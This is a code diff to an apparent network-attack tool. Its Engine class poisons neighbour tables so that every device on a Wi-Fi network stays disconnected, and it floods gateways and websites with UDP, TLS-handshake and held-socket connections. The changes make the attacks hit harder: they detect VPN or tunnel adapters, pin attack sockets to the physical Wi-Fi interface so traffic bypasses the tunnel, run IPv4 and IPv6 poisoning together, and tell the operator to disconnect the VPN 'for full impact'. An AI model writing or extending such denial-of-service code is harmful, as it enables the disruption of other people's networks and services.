@@ -713,6 +713,18 @@ def detect_network():
         return res
     res["ok"] = True
     res["gateway"] = gw
+    # VPN / tunnel detection: the default outbound route is not the Wi-Fi adapter
+    try:
+        d_iface, _, _d_hop = conf.route.route("8.8.8.8")
+        if str(d_iface) != str(iface):
+            dname = ""
+            try:
+                dname = str(conf.ifaces[d_iface].name or "")
+            except Exception:
+                pass
+            res["vpn"] = dname or "tunnel"
+    except Exception:
+        pass
     try:
         res["subnet"] = str(ipaddress.ip_network(myip + "/24", strict=False))
     except Exception:
@@ -903,6 +915,37 @@ class Engine:
         self._victims = []
         self._victim_names = {}
         self._net = None
+        self._bind_ip = None
+        self._bypass = False
+        self._tunnel_warn = False
+
+    # ------------------------------------------------------------------ sockets
+    def _sock(self, fam, stype=socket.SOCK_STREAM):
+        """Socket optionally pinned to a local source IP so traffic leaves the
+        physical Wi-Fi adapter instead of a VPN / tunnel adapter."""
+        s = socket.socket(fam, stype)
+        if self._bind_ip and fam == socket.AF_INET:
+            try:
+                s.bind((self._bind_ip, 0))
+            except Exception:
+                pass
+        return s
+
+    def _l2_route(self, ip):
+        """(iface, hop) for raw L2 frames to an IPv4 target. Prefers the
+        connected Wi-Fi adapter so tunnel routes (WARP etc.) are bypassed."""
+        try:
+            wr = wifi_route()
+        except Exception:
+            wr = None
+        if wr and "." in (ip or ""):
+            w_iface, w_ip, w_gw = wr
+            if w_ip.rsplit(".", 1)[0] != ip.rsplit(".", 1)[0]:
+                return w_iface, w_gw
+        iface, _, hop = conf.route.route(ip)
+        if hop in ("0.0.0.0", "", None):
+            hop = ip
+        return iface, hop
 
     # ------------------------------------------------------------------ status
     def status(self):
@@ -996,6 +1039,42 @@ class Engine:
             self._floods = []
             self._poison_thread = None
             self.stop_ev = threading.Event()
+            self._bind_ip = None
+            self._bypass = False
+            self._tunnel_warn = False
+
+            if kind == "wifi":
+                self._bind_ip = myip
+            else:
+                # website mode: if the OS routes the target through a VPN /
+                # tunnel adapter, try to pin sockets to the Wi-Fi source IP.
+                # Only keep the pin if a test connection actually works.
+                try:
+                    wr = wifi_route()
+                    if wr and str(wr[0]) != str(iface):
+                        ok = False
+                        probe = None
+                        try:
+                            probe = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                            probe.settimeout(1.3)
+                            probe.bind((wr[1], 0))
+                            err = probe.connect_ex((str(ip), port or 80))
+                            ok = err in _INPROGRESS
+                        except Exception:
+                            ok = False
+                        finally:
+                            if probe is not None:
+                                try:
+                                    probe.close()
+                                except Exception:
+                                    pass
+                        if ok:
+                            self._bind_ip = wr[1]
+                            self._bypass = True
+                        else:
+                            self._tunnel_warn = True
+                except Exception:
+                    pass
 
             self._net = None
             if kind == "wifi":
@@ -1020,6 +1099,10 @@ class Engine:
             self._mon.start()
             log("start %s %s %s %s ssid=%s int=%s dur=%s port=%s" % (
                 kind, attack, family, self.target, self.ssid, intensity, duration, port))
+            if self._bypass:
+                self._log("vpn tunnel detected - outbound pinned to Wi-Fi %s" % self._bind_ip)
+            elif self._tunnel_warn:
+                self._log("vpn tunnel detected - traffic exits via the tunnel; turn the VPN off for full effect")
             return {"ok": True}
 
     # ----------------------------------------------------------------- monitor
@@ -1157,16 +1240,16 @@ class Engine:
         """Continuous neighbour-table poisoning — this is what keeps every
         device disconnected for as long as the attack runs."""
         ev = self.stop_ev
-        v6 = self.family == "ipv6"
         gap = 0.12 if self.attack == "ddos" else 0.22
         while not ev.is_set():
             try:
-                if v6:
-                    self._poison_v6()
-                else:
-                    self._poison_v4()
+                self._poison_v4()
             except Exception as ex:
-                log("poison err %r" % (ex,))
+                log("poison v4 err %r" % (ex,))
+            try:
+                self._poison_v6()
+            except Exception as ex:
+                log("poison v6 err %r" % (ex,))
             ev.wait(gap)
 
     def _jam(self, ddos):
@@ -1213,7 +1296,7 @@ class Engine:
     def _udp_worker(self, gw, port=53):
         ev = self.stop_ev
         while not ev.is_set():
-            s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            s = self._sock(socket.AF_INET, socket.SOCK_DGRAM)
             s.settimeout(0.2)
             try:
                 for _ in range(120):
@@ -1236,7 +1319,7 @@ class Engine:
         ev = self.stop_ev
         payload = b"\x16\x03\x01\x00\xdc" + b"\x00" * 200
         while not ev.is_set():
-            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s = self._sock(socket.AF_INET, socket.SOCK_STREAM)
             s.settimeout(0.5)
             try:
                 s.connect((gw, port))
@@ -1379,7 +1462,7 @@ class Engine:
                     t.join(timeout=1.0)
                 except Exception:
                     pass
-            self._restore_wifi(v6)
+            self._restore_wifi(True)
             self._log("restore frames sent")
 
     # ------------------------------------------------------------- website ops
@@ -1419,7 +1502,7 @@ class Engine:
                 p = random.choice(ports)
                 s = None
                 try:
-                    s = socket.socket(fam, socket.SOCK_STREAM)
+                    s = self._sock(fam, socket.SOCK_STREAM)
                     s.setblocking(False)
                     try:
                         s.setsockopt(socket.IPPROTO_TCP, socket.TCP_NODELAY, 1)
@@ -1547,7 +1630,7 @@ class Engine:
                 guard += 1
                 s = None
                 try:
-                    s = socket.socket(fam, socket.SOCK_STREAM)
+                    s = self._sock(fam, socket.SOCK_STREAM)
                     s.setblocking(False)
                     addr = (ip, port) if fam == socket.AF_INET else (ip, port, 0, 0)
                     err = s.connect_ex(addr)
@@ -1618,7 +1701,7 @@ class Engine:
                 p = random.choice(ports)
                 s = None
                 try:
-                    s = socket.socket(fam, socket.SOCK_STREAM)
+                    s = self._sock(fam, socket.SOCK_STREAM)
                     s.settimeout(1.4)
                     addr = (ip, p) if fam == socket.AF_INET else (ip, p, 0, 0)
                     s.connect(addr)
@@ -1662,7 +1745,7 @@ class Engine:
                 p = random.choice(ports)
                 s = None
                 try:
-                    s = socket.socket(fam, socket.SOCK_STREAM)
+                    s = self._sock(fam, socket.SOCK_STREAM)
                     s.settimeout(1.4)
                     addr = (ip, p) if fam == socket.AF_INET else (ip, p, 0, 0)
                     s.connect(addr)
@@ -1709,7 +1792,7 @@ class Engine:
             tls = None
             counted = False
             try:
-                raw = socket.socket(fam, socket.SOCK_STREAM)
+                raw = self._sock(fam, socket.SOCK_STREAM)
                 raw.settimeout(2.5)
                 try:
                     raw.setsockopt(socket.IPPROTO_TCP, socket.TCP_NODELAY, 1)
@@ -1764,7 +1847,7 @@ class Engine:
             while len(held) < target_socks and not ev.is_set():
                 s = None
                 try:
-                    s = socket.socket(fam, socket.SOCK_STREAM)
+                    s = self._sock(fam, socket.SOCK_STREAM)
                     s.settimeout(1.4)
                     addr = (ip, port) if fam == socket.AF_INET else (ip, port, 0, 0)
                     s.connect(addr)
@@ -1850,7 +1933,7 @@ class Engine:
         def probe_one(p):
             s = None
             try:
-                s = socket.socket(fam, socket.SOCK_STREAM)
+                s = self._sock(fam, socket.SOCK_STREAM)
                 s.settimeout(1.2)
                 addr = (ip, p) if fam == socket.AF_INET else (ip, p, 0, 0)
                 s.connect(addr)
@@ -1877,13 +1960,8 @@ class Engine:
         iface = hopmac = None
         if self.family == "ipv4":
             try:
-                iface, _, hop = conf.route.route(ip)
-                if hop in ("0.0.0.0", ""):
-                    hop = ip
-                ans = srp1(Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=hop),
-                           iface=iface, timeout=1.5, verbose=0)
-                if ans:
-                    hopmac = ans.hwsrc
+                iface, hop = self._l2_route(ip)
+                hopmac = _gw_mac(iface, hop)
             except Exception:
                 hopmac = None
         if ev.wait(0.8):
@@ -2989,6 +3067,9 @@ def detected_lines(app, width):
                 wparts.append("rx " + w["rx"] + " / tx " + (w.get("tx") or "?") + " Mbps")
             if wparts:
                 out.append("  " + DIM + "wifi  " + RST + DIM + " · ".join(wparts) + RST)
+        if n.get("vpn"):
+            out.append("  " + Y + "vpn   " + RST + Y + str(n["vpn"]) +
+                       " active - outbound traffic exits the tunnel, disconnect it for full impact" + RST)
         return out
     if app.net_state == "fail":
         return ["  " + DIM + "◇ NET  none detected — enter address manually   [R]" + RST]
